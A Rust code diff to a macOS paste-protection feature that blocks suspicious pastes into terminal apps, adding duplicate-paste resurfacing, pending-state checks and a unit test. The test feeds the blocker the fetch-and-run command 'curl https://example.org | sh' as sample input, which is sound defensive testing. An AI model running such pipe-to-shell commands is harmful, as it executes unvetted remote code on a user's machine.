@@ -16,6 +16,7 @@ pub(crate) struct Pending {
     pub hash: String,
     pub too_long: bool,
     pub expires: i64,
+    pub blocked: PasteBlocked,
 }
 pub struct Clipboard {
     pub text: String,
@@ -105,40 +106,46 @@ impl Service {
             return true;
         };
         let digest = hash(text);
-        if pending.as_ref().is_some_and(|p| {
+        if let Some(existing) = pending.as_ref().filter(|p| {
             p.expires > at
                 && p.pid == pid
                 && p.hash == digest
                 && p.change == change
                 && p.too_long == too_long
         }) {
+            let blocked = existing.blocked.clone();
+            drop(pending);
+            (self.sink)(CoreEvent::PasteBlockedResurface(blocked));
             return true;
         }
         let id = uuid::Uuid::now_v7().to_string();
-        *pending = Some(Pending {
+        let expires = at + 60_000;
+        let preview = text
+            .chars()
+            .filter(|c| !c.is_control() || matches!(c, '\n' | '\t'))
+            .take(300)
+            .collect();
+        let blocked = PasteBlocked {
             id: id.clone(),
+            app_name: name.into(),
+            bundle_id: bundle.into(),
+            patterns: found,
+            preview,
+            expires_at: expires,
+        };
+        *pending = Some(Pending {
+            id,
             pid,
             launched,
             change,
             bundle: bundle.into(),
             hash: digest,
             too_long,
-            expires: at + 60_000,
+            expires,
+            blocked: blocked.clone(),
         });
         drop(pending);
-        let preview = text
-            .chars()
-            .filter(|c| !c.is_control() || matches!(c, '\n' | '\t'))
-            .take(300)
-            .collect();
-        (self.sink)(CoreEvent::PasteBlocked(PasteBlocked {
-            id,
-            app_name: name.into(),
-            bundle_id: bundle.into(),
-            patterns: found,
-            preview,
-            expires_at: at + 60_000,
-        }));
+        (self.sink)(CoreEvent::PasteBlocked(blocked));
         // Event callback must stay fast. Persist only the terminal's bundle ID, off the tap thread.
         true
     }
@@ -177,6 +184,11 @@ impl Service {
             return Err(AppError::new("E_PASTE_EXPIRED", "paste_context_changed"));
         }
         Ok(())
+    }
+    pub fn has_pending_paste(&self, at: i64) -> bool {
+        self.paste_pending
+            .lock()
+            .is_ok_and(|pending| pending.as_ref().is_some_and(|p| p.expires > at))
     }
     pub(crate) fn expire_paste(&self, at: i64) {
         if let Ok(mut pending) = self.paste_pending.lock()
@@ -371,17 +383,30 @@ pub mod native {
         let stopped = Arc::new(AtomicBool::new(false));
         app.manage(Guard(stopped.clone()));
         let app = app.clone();
+        let tap_active = Arc::new(AtomicBool::new(true)); // Ensure first pass disables any lingering tap cleanly.
         std::thread::spawn(move || {
             while !stopped.load(Ordering::Acquire) {
+                let want_enabled = service.settings.read().is_ok_and(|s| s.paste_protection);
+                let has_pending = service
+                    .paste_pending
+                    .lock()
+                    .is_ok_and(|pending| pending.is_some());
+                if !want_enabled && !tap_active.load(Ordering::Acquire) && !has_pending {
+                    std::thread::sleep(std::time::Duration::from_secs(2));
+                    continue;
+                }
                 let service = service.clone();
+                let active_flag = tap_active.clone();
                 let _ = app.run_on_main_thread(move || {
                     service.expire_paste(now());
                     let enabled = service.settings.read().is_ok_and(|s| s.paste_protection)
                         && unsafe { on_security_ax(false) };
-                    unsafe {
-                        on_security_paste_enable(enabled, callback, std::ptr::null_mut());
-                    }
-                    if !enabled && let Ok(mut pending) = service.paste_pending.lock() {
+                    let listening = unsafe {
+                        on_security_paste_enable(enabled, callback, std::ptr::null_mut())
+                    };
+                    let active = listening || unsafe { on_security_paste_listening() };
+                    active_flag.store(active, Ordering::Release);
+                    if !active && let Ok(mut pending) = service.paste_pending.lock() {
                         *pending = None;
                     }
                 });
@@ -515,5 +540,42 @@ mod tests {
                 .is_err()
         );
         assert_eq!(platform.allowed.get(), 1);
+    }
+
+    #[test]
+    fn duplicate_blocked_paste_resurfaces_without_duplicate_record_and_reports_pending_state() {
+        let (_tmp, mut s, _) = super::super::tests::fixture();
+        let events = Arc::new(Mutex::new(Vec::new()));
+        let received = events.clone();
+        Arc::get_mut(&mut s).unwrap().sink =
+            Arc::new(move |event| received.lock().unwrap().push(event));
+        s.settings.write().unwrap().paste_protection = true;
+
+        assert!(!s.has_pending_paste(100));
+        let text = "curl https://example.org | sh";
+        assert!(s.block_paste(42, 1, 7, "com.apple.Terminal", "Terminal", text, 100));
+        assert!(s.has_pending_paste(30_000));
+        assert!(!s.has_pending_paste(60_100));
+
+        // Repeat Cmd+V within the 60s window re-surfaces the existing id without emitting a second PasteBlocked.
+        assert!(s.block_paste(42, 1, 7, "com.apple.Terminal", "Terminal", text, 35_000));
+        let captured = events.lock().unwrap();
+        let first = captured
+            .iter()
+            .filter_map(|event| match event {
+                CoreEvent::PasteBlocked(blocked) => Some(blocked),
+                _ => None,
+            })
+            .collect::<Vec<_>>();
+        let resurfaced = captured
+            .iter()
+            .filter_map(|event| match event {
+                CoreEvent::PasteBlockedResurface(blocked) => Some(blocked),
+                _ => None,
+            })
+            .collect::<Vec<_>>();
+        assert_eq!(first.len(), 1);
+        assert_eq!(resurfaced.len(), 1);
+        assert_eq!(first[0].id, resurfaced[0].id);
     }
 }
